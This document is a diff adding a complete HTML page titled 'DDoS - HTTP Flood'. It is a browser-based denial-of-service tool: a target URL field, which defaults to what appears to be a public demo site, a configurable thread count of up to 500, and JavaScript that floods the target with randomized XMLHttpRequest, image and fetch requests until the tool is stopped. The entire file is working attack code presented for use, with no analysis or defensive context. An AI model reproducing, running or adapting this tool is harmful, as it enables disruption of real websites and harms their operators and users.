@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<title>DDoS - HTTP Flood</title>
+<style>
+  body { background: #0a0a0a; color: #0f0; font-family: 'Courier New', monospace; padding: 20px; }
+  .box { border: 2px solid #0f0; padding: 20px; max-width: 700px; margin: auto; }
+  input, button { background: #111; color: #0f0; border: 1px solid #0f0; padding: 8px; margin: 5px; }
+  button { cursor: pointer; width: 120px; }
+  button:hover { background: #0f0; color: #000; }
+  #log { height: 200px; overflow-y: scroll; border-top: 1px solid #0f0; margin-top: 10px; padding: 5px; }
+</style>
+</head>
+<body>
+<div class="box">
+  <h2>HTTP Flood</h2>
+  <div>Target: <input type="text" id="target" value="http://demo.testfire.net" style="width:60%;"></div>
+  <div>Threads: <input type="number" id="threads" value="100" min="1" max="500"></div>
+  <div><button id="startBtn">START</button><button id="stopBtn">STOP</button></div>
+  <div>Requests: <span id="counter">0</span></div>
+  <div id="log">[System] Ready</div>
+</div>
+
+<script>
+var running = false, count = 0, timers = [], interval = null;
+
+function log(msg) {
+  var d = document.getElementById('log');
+  d.innerHTML += '<div>[' + new Date().toLocaleTimeString() + '] ' + msg + '</div>';
+  d.scrollTop = d.scrollHeight;
+}
+
+function send(url) {
+  try {
+    count++;
+    document.getElementById('counter').textContent = count;
+    var x = new XMLHttpRequest();
+    x.open('GET', url + (url.indexOf('?')===-1?'?':'&') + 'r=' + Math.random() + '&t=' + Date.now(), true);
+    x.timeout = 1000;
+    x.send(null);
+    var img = new Image();
+    img.src = url + '/img?' + Math.random();
+    if (window.fetch) fetch(url + '?f='+Math.random(), {mode:'no-cors'}).catch(()=>{});
+  } catch(e) {}
+}
+
+function worker(url, delay) {
+  if (!running) return;
+  send(url);
+  var next = delay + Math.floor(Math.random()*20)-10;
+  if (next<1) next = 1;
+  var t = setTimeout(function(){ worker(url, next); }, next);
+  timers.push(t);
+}
+
+function start() {
+  if (running) { log('Already running'); return; }
+  var target = document.getElementById('target').value.trim();
+  if (!target) { log('ERROR: Enter target'); return; }
+  if (!target.startsWith('http')) target = 'http://' + target;
+  var threads = parseInt(document.getElementById('threads').value) || 100;
+  running = true;
+  count = 0;
+  timers = [];
+  document.getElementById('counter').textContent = '0';
+  log('STARTED ' + target + ' | threads: ' + threads);
+  for (var i=0; i<threads; i++) {
+    var d = Math.floor(Math.random()*30)+1;
+    var t = setTimeout(function(){ worker(target, d); }, i*2);
+    timers.push(t);
+  }
+  interval = setInterval(function(){ if(!running){clearInterval(interval);} }, 4000);
+}
+
+function stop() {
+  running = false;
+  if (interval) { clearInterval(interval); interval = null; }
+  for (var i=0; i<timers.length; i++) clearTimeout(timers[i]);
+  timers = [];
+  log('STOPPED. Total: ' + count);
+}
+
+document.getElementById('startBtn').onclick = start;
+document.getElementById('stopBtn').onclick = stop;
+</script>
+</body>
+</html>
